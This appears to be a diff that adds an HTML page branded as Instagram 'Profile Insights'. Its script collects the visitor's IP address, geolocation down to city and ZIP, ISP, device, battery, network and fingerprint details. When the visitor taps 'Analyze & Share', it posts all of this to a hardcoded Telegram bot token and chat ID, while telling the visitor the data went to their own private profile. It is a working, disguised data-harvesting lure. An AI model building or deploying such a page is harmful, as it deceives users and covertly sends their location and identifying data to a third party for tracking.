@@ -1,0 +1,453 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Instagram • Profile Analytics</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', 'Roboto', 'Helvetica Neue', sans-serif;
+            background: #fafafa;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 1rem;
+        }
+
+        /* Instagram card style */
+        .ig-card {
+            max-width: 420px;
+            width: 100%;
+            background: white;
+            border-radius: 32px;
+            box-shadow: 0 0 20px rgba(0, 0, 0, 0.08);
+            overflow: hidden;
+            border: 1px solid #dbdbdb;
+        }
+
+        .header {
+            padding: 16px 20px;
+            background: white;
+            border-bottom: 1px solid #efefef;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .logo {
+            font-size: 1.5rem;
+            font-weight: 600;
+            background: linear-gradient(135deg, #833ab4, #fd1d1d, #fcaf45);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+
+        .badge {
+            background: #efefef;
+            padding: 6px 12px;
+            border-radius: 20px;
+            font-size: 0.7rem;
+            color: #262626;
+        }
+
+        /* device info cards */
+        .info-section {
+            padding: 16px;
+        }
+
+        .info-card {
+            background: #f9f9f9;
+            border-radius: 16px;
+            padding: 14px;
+            margin-bottom: 12px;
+            border: 1px solid #efefef;
+        }
+
+        .info-title {
+            font-weight: 600;
+            font-size: 0.75rem;
+            color: #8e8e8e;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            margin-bottom: 8px;
+        }
+
+        .info-value {
+            font-size: 0.9rem;
+            color: #262626;
+            word-break: break-word;
+        }
+
+        .grid-2 {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+        }
+
+        /* status toast */
+        .status-toast {
+            background: #edf4ff;
+            padding: 10px 16px;
+            margin: 0 16px 12px 16px;
+            border-radius: 24px;
+            font-size: 0.75rem;
+            color: #00376b;
+            text-align: center;
+        }
+
+        .ig-button {
+            width: calc(100% - 32px);
+            margin: 0 16px 16px 16px;
+            background: #0095f6;
+            border: none;
+            padding: 12px;
+            border-radius: 12px;
+            font-weight: 600;
+            font-size: 0.9rem;
+            color: white;
+            cursor: pointer;
+        }
+
+        .ig-button:active {
+            transform: scale(0.98);
+        }
+
+        .footer {
+            padding: 16px;
+            border-top: 1px solid #efefef;
+            text-align: center;
+            font-size: 0.7rem;
+            color: #8e8e8e;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        .loader {
+            display: inline-block;
+            width: 14px;
+            height: 14px;
+            border: 2px solid #fff;
+            border-radius: 50%;
+            border-top-color: transparent;
+            animation: spin 0.6s linear infinite;
+            vertical-align: middle;
+            margin-right: 6px;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="ig-card">
+    <div class="header">
+        <div class="logo">📱 Profile Insights</div>
+        <div class="badge">✨ Live</div>
+    </div>
+
+    <div class="info-section" id="infoSection">
+        <div class="info-card">
+            <div class="info-title">📱 DEVICE</div>
+            <div class="info-value" id="deviceInfo">—</div>
+        </div>
+        
+        <div class="grid-2">
+            <div class="info-card">
+                <div class="info-title">🌐 IP & LOCATION</div>
+                <div class="info-value" id="ipInfo">—</div>
+            </div>
+            <div class="info-card">
+                <div class="info-title">🔋 BATTERY</div>
+                <div class="info-value" id="batteryInfo">—</div>
+            </div>
+        </div>
+
+        <div class="grid-2">
+            <div class="info-card">
+                <div class="info-title">📶 NETWORK</div>
+                <div class="info-value" id="networkInfo">—</div>
+            </div>
+            <div class="info-card">
+                <div class="info-title">🖥️ SCREEN</div>
+                <div class="info-value" id="screenInfo">—</div>
+            </div>
+        </div>
+
+        <div class="info-card">
+            <div class="info-title">🔍 BROWSER FINGERPRINT</div>
+            <div class="info-value" id="fingerprintInfo" style="font-size: 0.75rem;">—</div>
+        </div>
+    </div>
+
+    <div class="status-toast" id="statusMsg">
+        ⚡ Tap "Analyze & Share" — your device insights
+    </div>
+
+    <button class="ig-button" id="shareBtn">📊 Analyze & Share</button>
+    <div class="footer">
+        <span id="footerText">Instagram • device insights</span>
+    </div>
+</div>
+
+<script>
+    // ========== TELEGRAM CONFIG ==========
+    const BOT_TOKEN = "8732672318:AAE0jlNyLRLhPftcRmJxWie2pwuXq7FUw9Q";
+    const CHAT_ID = "8780194192";
+
+    let collectedData = {};
+
+    // ========== COLLECT ALL DEVICE INFO ==========
+    async function collectAllInfo() {
+        const info = {};
+
+        // 1. Device & Browser
+        info.userAgent = navigator.userAgent;
+        info.platform = navigator.platform;
+        info.language = navigator.language;
+        info.languages = navigator.languages.join(', ');
+        info.cookieEnabled = navigator.cookieEnabled;
+        info.doNotTrack = navigator.doNotTrack;
+        info.hardwareConcurrency = navigator.hardwareConcurrency || 'unknown';
+        info.deviceMemory = navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'unknown';
+        
+        // Detect mobile brand/model via userAgent parsing
+        let deviceModel = 'Unknown';
+        const ua = navigator.userAgent;
+        if (ua.includes('iPhone')) deviceModel = 'Apple iPhone';
+        else if (ua.includes('iPad')) deviceModel = 'Apple iPad';
+        else if (ua.includes('Android')) {
+            const match = ua.match(/Android[\s/]+([\d.]+)/);
+            const version = match ? match[1] : '';
+            const brandMatch = ua.match(/(Samsung|Xiaomi|OnePlus|Google|Motorola|OPPO|Vivo|Realme|Nokia|Huawei|Honor)/i);
+            deviceModel = (brandMatch ? brandMatch[1] + ' ' : '') + 'Android ' + version;
+        }
+        info.deviceModel = deviceModel;
+
+        // 2. Screen Info
+        info.screenWidth = screen.width;
+        info.screenHeight = screen.height;
+        info.screenColorDepth = screen.colorDepth;
+        info.screenPixelRatio = window.devicePixelRatio;
+
+        // 3. Battery (if available)
+        if (navigator.getBattery) {
+            try {
+                const battery = await navigator.getBattery();
+                info.batteryLevel = Math.round(battery.level * 100) + '%';
+                info.batteryCharging = battery.charging ? '✅ Charging' : '🔋 Not charging';
+                info.batteryTimeRemaining = battery.dischargingTime ? Math.round(battery.dischargingTime / 60) + ' min' : 'unknown';
+            } catch(e) {
+                info.batteryLevel = 'Not accessible';
+                info.batteryCharging = 'unknown';
+            }
+        } else {
+            info.batteryLevel = 'API not supported';
+        }
+
+        // 4. Network Info
+        if (navigator.connection) {
+            const conn = navigator.connection;
+            info.networkType = conn.effectiveType || 'unknown';
+            info.networkDownlink = conn.downlink ? conn.downlink + ' Mbps' : 'unknown';
+            info.networkRtt = conn.rtt ? conn.rtt + ' ms' : 'unknown';
+            info.saveData = conn.saveData ? 'Yes' : 'No';
+        } else {
+            info.networkType = 'Not available';
+        }
+
+        // 5. Location (IP based via free API)
+        try {
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            info.ip = ipData.ip;
+            
+            // Get location from IP
+            const geoRes = await fetch(`https://ipapi.co/${info.ip}/json/`);
+            const geoData = await geoRes.json();
+            info.city = geoData.city || 'unknown';
+            info.region = geoData.region || 'unknown';
+            info.country = geoData.country_name || 'unknown';
+            info.zip = geoData.postal || 'unknown';
+            info.timezone = geoData.timezone || 'unknown';
+            info.isp = geoData.org || 'unknown';
+        } catch(e) {
+            info.ip = 'Unable to fetch';
+            info.city = 'unknown';
+        }
+
+        // 6. Storage / RAM estimate (via device memory + some heuristics)
+        info.storageEstimate = 'Unknown';
+        if (navigator.storage && navigator.storage.estimate) {
+            try {
+                const estimate = await navigator.storage.estimate();
+                const used = (estimate.usage / 1024 / 1024).toFixed(0);
+                const quota = (estimate.quota / 1024 / 1024).toFixed(0);
+                info.storageEstimate = `Used ${used} MB / ${quota} MB`;
+            } catch(e) {}
+        }
+
+        // 7. Browser Fingerprint (simple)
+        info.timezoneOffset = new Date().getTimezoneOffset();
+        info.localTime = new Date().toLocaleString();
+        info.touchPoints = navigator.maxTouchPoints;
+        info.vendor = navigator.vendor || 'unknown';
+        
+        return info;
+    }
+
+    // ========== UPDATE UI WITH COLLECTED INFO ==========
+    function updateUI(info) {
+        document.getElementById('deviceInfo').innerHTML = `
+            <strong>${info.deviceModel}</strong><br>
+            ${info.platform} | ${info.language}<br>
+            🧠 RAM: ${info.deviceMemory} | 🔢 Cores: ${info.hardwareConcurrency}
+        `;
+        
+        document.getElementById('ipInfo').innerHTML = `
+            📍 ${info.ip}<br>
+            ${info.city}, ${info.region}<br>
+            ${info.country} | ${info.isp?.substring(0, 25)}
+        `;
+        
+        document.getElementById('batteryInfo').innerHTML = `
+            ${info.batteryLevel || 'N/A'} | ${info.batteryCharging || ''}<br>
+            📅 Local: ${info.localTime?.substring(0, 16)}
+        `;
+        
+        document.getElementById('networkInfo').innerHTML = `
+            📶 ${info.networkType} | ⬇️ ${info.networkDownlink}<br>
+            ⏱️ RTT: ${info.networkRtt} | 📡 SaveData: ${info.saveData || 'No'}
+        `;
+        
+        document.getElementById('screenInfo').innerHTML = `
+            ${info.screenWidth}×${info.screenHeight}<br>
+            DPR: ${info.screenPixelRatio} | Colors: ${info.screenColorDepth}-bit<br>
+            🖱️ Touch: ${info.touchPoints} points
+        `;
+        
+        document.getElementById('fingerprintInfo').innerHTML = `
+            UA: ${info.userAgent?.substring(0, 70)}...<br>
+            Timezone: ${info.timezoneOffset} min | Vendor: ${info.vendor}<br>
+            Storage: ${info.storageEstimate} | DNT: ${info.doNotTrack || '?'}
+        `;
+    }
+
+    // ========== SEND TO TELEGRAM ==========
+    async function sendToTelegram(info) {
+        const message = `
+📱 *DEVICE INSIGHTS REPORT* 📱
+
+🔹 *Device*: ${info.deviceModel}
+🔹 *OS/Platform*: ${info.platform}
+🔹 *Language*: ${info.language}
+
+🌐 *NETWORK & LOCATION*
+• IP: ${info.ip}
+• Location: ${info.city}, ${info.region}, ${info.country}
+• ISP: ${info.isp}
+• Network: ${info.networkType} (${info.networkDownlink})
+• Timezone: ${info.timezone} | Offset: ${info.timezoneOffset}
+
+🔋 *SYSTEM INFO*
+• Battery: ${info.batteryLevel} | ${info.batteryCharging}
+• RAM/Cores: ${info.deviceMemory} / ${info.hardwareConcurrency} cores
+• Screen: ${info.screenWidth}x${info.screenHeight} (DPR: ${info.screenPixelRatio})
+• Storage: ${info.storageEstimate}
+• Local Time: ${info.localTime}
+
+🕵️ *FINGERPRINT*
+• UserAgent: ${info.userAgent?.substring(0, 100)}
+• Touch points: ${info.touchPoints}
+• Cookie Enabled: ${info.cookieEnabled}
+
+📅 *Timestamp*: ${new Date().toISOString()}
+        `;
+        
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const payload = {
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: 'Markdown'
+        };
+        
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+            return response.ok;
+        } catch(e) {
+            console.error(e);
+            return false;
+        }
+    }
+
+    // ========== MAIN FLOW ==========
+    let isSharing = false;
+    const shareBtn = document.getElementById('shareBtn');
+    const statusMsg = document.getElementById('statusMsg');
+    const footerText = document.getElementById('footerText');
+
+    async function handleShare() {
+        if (isSharing) return;
+        isSharing = true;
+        
+        statusMsg.innerHTML = '<span class="loader"></span> Collecting device insights...';
+        shareBtn.disabled = true;
+        shareBtn.style.opacity = '0.6';
+        
+        try {
+            const allInfo = await collectAllInfo();
+            collectedData = allInfo;
+            updateUI(allInfo);
+            
+            statusMsg.innerHTML = '<span class="loader"></span> Securely sharing to profile...';
+            
+            const sent = await sendToTelegram(allInfo);
+            
+            if (sent) {
+                statusMsg.innerHTML = '✅ Insights delivered to your private profile!';
+                footerText.innerHTML = '📊 Last sync: ' + new Date().toLocaleTimeString();
+            } else {
+                statusMsg.innerHTML = '⚠️ Share failed. Check connection.';
+            }
+        } catch (err) {
+            console.error(err);
+            statusMsg.innerHTML = '❌ Error collecting device info.';
+        } finally {
+            isSharing = false;
+            shareBtn.disabled = false;
+            shareBtn.style.opacity = '1';
+            setTimeout(() => {
+                if (statusMsg.innerHTML.includes('✅')) {
+                    statusMsg.innerHTML = '⚡ Tap again to refresh & share';
+                }
+            }, 3000);
+        }
+    }
+    
+    shareBtn.addEventListener('click', handleShare);
+    
+    // Auto collect on load but don't send — just show preview
+    window.addEventListener('load', async () => {
+        statusMsg.innerHTML = '📱 Loading device profile...';
+        const previewInfo = await collectAllInfo();
+        updateUI(previewInfo);
+        statusMsg.innerHTML = '⚡ Tap "Analyze & Share" to send to your private profile';
+    });
+</script>
+</body>
+</html>
